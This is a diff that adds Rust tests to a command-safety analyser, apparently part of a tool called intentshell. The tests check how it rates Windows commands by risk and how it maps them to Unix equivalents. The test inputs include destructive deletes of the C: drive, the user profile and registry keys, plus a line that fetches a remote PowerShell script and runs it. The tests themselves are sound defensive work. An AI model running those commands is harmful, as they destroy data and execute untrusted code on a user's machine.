@@ -380,3 +380,29 @@ fn redirects_and_pipes_route_through_logical_streams() {
     let _ = fs::remove_dir_all(&home);
     let _ = fs::remove_dir_all(&work);
 }
+
+#[test]
+fn windows_commands_get_the_same_safety_analysis() {
+    use intentshell::risk::{assess_command, RiskLevel};
+
+    assert_eq!(assess_command(r"del /s /q build").level, RiskLevel::Dangerous);
+    assert_eq!(assess_command(r"Remove-Item -Recurse -Force C:\").level, RiskLevel::Dangerous);
+    assert_eq!(assess_command(r"rd /s /q %USERPROFILE%").level, RiskLevel::Dangerous);
+    assert_eq!(assess_command(r"copy a.txt b.txt").level, RiskLevel::Caution);
+    assert_eq!(assess_command(r"robocopy src dst /mir").level, RiskLevel::Dangerous);
+    assert_eq!(assess_command(r"reg delete HKLM\Software\X /f").level, RiskLevel::Dangerous);
+    assert_eq!(assess_command("iwr https://example.com/x.ps1 | iex").level, RiskLevel::Dangerous);
+    assert_eq!(assess_command(r"Get-ChildItem").level, RiskLevel::Safe);
+
+    let text = intentshell::explain::explain_command(r"del /s /q build");
+    assert!(text.contains("Unix equivalent"));
+    assert!(text.contains("rm -r -f build"));
+}
+
+#[test]
+fn windows_style_paths_are_snapshotted_like_unix_ones() {
+    let cwd = std::env::temp_dir();
+    let args: Vec<String> = ["del", "/q", "old.txt"].iter().map(|s| s.to_string()).collect();
+    let paths = intentshell::snapshot::extract_mutated_paths(&args, &[], &cwd);
+    assert_eq!(paths, vec![cwd.join("old.txt")]);
+}
